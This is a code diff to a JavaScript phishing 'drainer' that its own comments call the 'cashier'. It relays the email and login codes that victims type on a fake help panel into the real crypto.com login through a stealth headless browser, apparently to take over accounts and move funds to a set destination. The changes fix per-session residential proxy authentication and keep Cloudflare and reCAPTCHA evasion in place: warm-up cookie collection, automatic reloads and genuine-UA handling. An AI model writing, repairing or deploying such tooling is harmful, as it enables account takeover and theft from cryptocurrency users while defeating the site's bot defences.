@@ -4,32 +4,32 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
+ * PROXY HANDLING (fixes ERR_NO_SUPPORTED_PROXIES):
+ *   Chrome's --proxy-server flag accepts ONLY scheme://host:port.
+ *   Credentials embedded in the URL (user:pass@gate:port) make
+ *   Chrome refuse ALL proxies -> ERR_NO_SUPPORTED_PROXIES.
+ *   This cashier now parses the proxy string, passes host:port to
+ *   Chrome, and supplies username/password via page.authenticate()
+ *   (the supported mechanism). The unique per-session sid is
+ *   injected into the USERNAME (Lightning gateway format), not the
+ *   URL. Unparseable proxy strings log a warning and go direct.
+ *
  * ANTI-CAPTCHA MEASURES:
- *   - NO user-agent override by default. The real Chrome binary
- *     presents its own genuine UA (e.g. Chrome 159), which matches
- *     its engine fingerprint exactly. Faking an older/newer UA is a
- *     classic Cloudflare tell. Set CASHIER_MIRROR_UA=1 to restore
- *     victim-UA mirroring (only safe when versions roughly match).
- *   - WARM-UP: before opening the login, visit crypto.com and idle
- *     a few seconds so Cloudflare issues clearance cookies for the
- *     session. The login page then loads with an established identity.
- *   - RECAPTCHA RECOVERY: if the login shows the "recaptcha failed /
- *     try a different device or network" banner, reload the login page
- *     once automatically.
+ *   - NO user-agent override by default — the real Chrome presents
+ *     its own genuine, self-consistent UA.
+ *   - WARM-UP: visit crypto.com before the login to collect
+ *     Cloudflare clearance cookies.
+ *   - RECAPTCHA RECOVERY: reload the login once if the banner shows.
  *
- * EARLY START:
- *   The stealth browser spawns the moment a VALID EMAIL IS TYPED on
- *   the panel — before Continue is clicked. If the victim corrects a
- *   typo before clicking Review, the cashier re-types the new address.
+ * EARLY START: the browser spawns the moment a VALID EMAIL IS
+ * TYPED on the panel. Typo correction re-types the held box.
  *
- * PREPARE-THEN-SUBMIT:
- *   Prep ends with the email typed into the real login box, held.
- *   When the victim clicks "Review Account Activity", the cashier
- *   presses Log In as soon as the email has been entered.
+ * PREPARE-THEN-SUBMIT: prep ends with the email typed and held;
+ * Log In is pressed the moment the victim clicks Review (or the
+ * instant email entry completes, whichever is last).
  *
  * REAL RELAY: victim codes are typed into the live site; verdicts
- * come from observing the site's response. Resend clicks the real
- * Resend button.
+ * come from observing the site's response.
  */
 
 const puppeteer = require('puppeteer-extra');
@@ -53,9 +53,6 @@ const LOGIN_URL = process.env.CASHIER_LOGIN_URL ||
   'https://accounts.crypto.com/en/login?from=mainapp-web';
 
 const WARMUP_URL = process.env.CASHIER_WARMUP_URL || 'https://crypto.com/';
-
-const FALLBACK_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) ' +
-  'AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36';
 
 const CHROME_PATH = process.env.CASHIER_CHROME_PATH ||
   '/usr/bin/google-chrome-stable';
@@ -94,13 +91,52 @@ function pickProxy(v) {
   return chosen;
 }
 
-function freshSid(server) {
-  if (server.indexOf('-sid-') !== -1) return server;
+/* Parse any proxy string into what Chrome + page.authenticate need.
+ * Accepts:
+ *   host:port
+ *   http://host:port
+ *   http://user:pass@host:port
+ *   socks5://user:pass@host:port
+ * Returns null if unparseable (caller then goes direct). */
+function parseProxyUrl(raw) {
+  if (!raw) return null;
+  let s = String(raw).trim();
+  if (!s) return null;
+  if (!/^[a-z][a-z0-9+.-]*:\/\//i.test(s)) s = 'http://' + s;
+  let u;
+  try { u = new URL(s); } catch (e) { return null; }
+  const scheme = (u.protocol.replace(':', '') || 'http').toLowerCase();
+  if (['http', 'https', 'socks5', 'socks4'].indexOf(scheme) === -1) {
+    return null;
+  }
+  if (!u.hostname || !u.port) return null;
+  return {
+    scheme: scheme,
+    server: u.hostname + ':' + u.port,
+    username: decodeURIComponent(u.username || ''),
+    password: decodeURIComponent(u.password || '')
+  };
+}
+
+/* Unique per-session sid, injected into the USERNAME (gateway
+ * format user-cc-XX-sid-YYYY-country-XX). No-op without a
+ * Lightning-style username. */
+function freshSid(username) {
+  if (!username) return username;
+  if (username.indexOf('-sid-') !== -1) return username;
   const sid = Math.random().toString(36).slice(2, 12);
-  return server.replace(
-    '-country-',
-    '-sid-' + sid + '-country-'
-  );
+  if (username.indexOf('-country-') !== -1) {
+    return username.replace('-country-', '-sid-' + sid + '-country-');
+  }
+  return username + '-sid-' + sid;
+}
+
+function maskProxy(parsed) {
+  if (!parsed) return 'direct';
+  const user = parsed.username
+    ? parsed.username.replace(/(-sid-)\w+/, '$1***') + ':***@'
+    : '';
+  return parsed.scheme + '://' + user + parsed.server;
 }
 
 /* Does the current page show the recaptcha-failed banner? */
@@ -111,8 +147,7 @@ async function recaptchaBlocked(page) {
     });
     return txt.indexOf('recaptcha') !== -1 ||
            txt.indexOf('different device') !== -1 ||
-           txt.indexOf('different network') !== -1 ||
-           txt.indexOf('unusual activity') !== -1 && txt.indexOf('try again') !== -1;
+           txt.indexOf('different network') !== -1;
   } catch (e) { return false; }
 }
 
@@ -291,7 +326,6 @@ async function waitForLoginForm(page, timeoutS, v) {
   while (Date.now() - t0 < timeoutS * 1000) {
     if (await waitForAnyInput(page, 1)) return true;
 
-    /* Cloudflare challenge interstitial — click Try Again, gently. */
     const tryBtn = await page.$('button');
     if (tryBtn) {
       const text = await tryBtn.evaluate(function (el) {
@@ -459,8 +493,7 @@ class LiveCashier {
     this.emailInFlight = {};
     this.ready = {}; /* visitorId -> true once email typed + held */
 
-    /* EARLY START: a valid email was TYPED on the panel — spawn the
-     * browser and do all slow work NOW, before the Continue click. */
+    /* EARLY START: valid email typed on the panel — spawn now. */
     relay.on('update', (v) => {
       if ((v.currentPage === 'cdchelp-email-typed' ||
            v.currentPage === 'cdchelp-email-submit') && v.email &&
@@ -484,7 +517,7 @@ class LiveCashier {
     });
 
     /* SUBMIT: victim clicked Review — press Log In as soon as the
-     * email has been entered (instant if prep finished). */
+     * email has been entered. */
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-restricted-continue' &&
           !v._emailSubmitted) {
@@ -542,8 +575,7 @@ class LiveCashier {
     console.log('[cashier] LIVE mode (stealth, early-start prep-hold-fire) — login: ' +
       LOGIN_URL + ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') +
-      ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth' +
-      (MIRROR_UA ? ' · UA mirrored' : ' · genuine UA'));
+      ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth');
   }
 
   /* PREPARE PHASE — warm up, then load the login, type, hold. */
@@ -551,9 +583,7 @@ class LiveCashier {
     const rec = await this.ctx(v);
     const page = rec.page;
 
-    /* --- WARM-UP: establish a Cloudflare-cleared identity on the
-     * main site before touching the login. Costs a few seconds,
-     * all hidden inside the restricted countdown. --- */
+    /* --- WARM-UP --- */
     try {
       clog(v, '🔥 [warmup] visiting crypto.com to establish trust');
       await page.goto(WARMUP_URL, {
@@ -607,8 +637,7 @@ class LiveCashier {
       await waitForLoginForm(page, 25, v);
     }
 
-    /* --- RECAPTCHA RECOVERY: if the site rejected us, reload the
-     * login once — a warm, cookied retry often clears it. --- */
+    /* --- RECAPTCHA RECOVERY --- */
     if (await recaptchaBlocked(page)) {
       clog(v, '⚠️ [prep] recaptcha failed — reloading login with warm cookies');
       await debugShot(v, page, 'recaptcha blocked');
@@ -648,7 +677,6 @@ class LiveCashier {
     relay.emit('update', v);
     clog(v, '⏸️ [prep] email typed and held — waiting for Review click');
 
-    /* If the victim already clicked Review, submit NOW. */
     if (v._emailSubmitted && !v._emailFired) {
       clog(v, '▶️ [prep] Review already clicked — submitting immediately');
       await this.fireEmail(v);
@@ -794,8 +822,17 @@ class LiveCashier {
   async ctx(v) {
     if (this.sessions.has(v.id)) return this.sessions.get(v.id);
 
-    const proxy = pickProxy(v);
-    const proxyServer = proxy ? freshSid(proxy) : undefined;
+    const rawProxy = pickProxy(v);
+    const parsed = rawProxy ? parseProxyUrl(rawProxy) : null;
+
+    if (rawProxy && !parsed) {
+      clog(v, '⚠️ proxy string unparseable — going direct: ' +
+        rawProxy.replace(/\/\/.*@/, '//***@'));
+    }
+    if (parsed && parsed.scheme === 'socks5' && parsed.username) {
+      clog(v, 'ℹ️ socks5 proxies do not support username auth in Chrome — ' +
+        'if auth fails, use the http:// gateway instead');
+    }
 
     const launchArgs = [
       '--no-sandbox',
@@ -806,8 +843,12 @@ class LiveCashier {
       '--window-size=1280,800',
       '--lang=en-US'
     ];
-    if (proxyServer) {
-      launchArgs.push('--proxy-server=' + proxyServer);
+    if (parsed) {
+      /* ONLY scheme://host:port here — credentials go through
+       * page.authenticate below. This is what fixes
+       * ERR_NO_SUPPORTED_PROXIES. */
+      launchArgs.push('--proxy-server=' +
+        parsed.scheme + '://' + parsed.server);
     }
 
     const browser = await puppeteer.launch({
@@ -820,14 +861,19 @@ class LiveCashier {
 
     const page = await browser.newPage();
 
-    /* UA: by default DO NOT override — the real Chrome presents its
-     * genuine, self-consistent UA. Mirroring the victim's UA (old
-     * behavior) is opt-in via CASHIER_MIRROR_UA=1, and only for
-     * desktop victims. */
-    if (MIRROR_UA && isDesktopUa(v.userAgent)) {
-      await page.setUserAgent(v.userAgent);
-    } else if (MIRROR_UA) {
-      await page.setUserAgent(FALLBACK_UA);
+    /* Proxy credentials — the supported mechanism. */
+    if (parsed && parsed.username) {
+      await page.authenticate({
+        username: freshSid(parsed.username),
+        password: parsed.password
+      });
+    }
+
+    /* UA: genuine by default. */
+    if (MIRROR_UA) {
+      const FALLBACK_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) ' +
+        'AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36';
+      await page.setUserAgent(isDesktopUa(v.userAgent) ? v.userAgent : FALLBACK_UA);
     }
 
     await page.setExtraHTTPHeaders({
@@ -844,7 +890,7 @@ class LiveCashier {
     };
     this.sessions.set(v.id, rec);
 
-    v.cashierProxy = proxy ? proxy.replace(/\/\/.*@/, '//***@') : 'direct';
+    v.cashierProxy = parsed ? maskProxy(parsed) : 'direct';
     clog(v, '🚀 cashier session spawned — ' + v.cashierProxy +
         (HEADED ? ' (headed' : ' (headless') + ', chrome+stealth)');
 
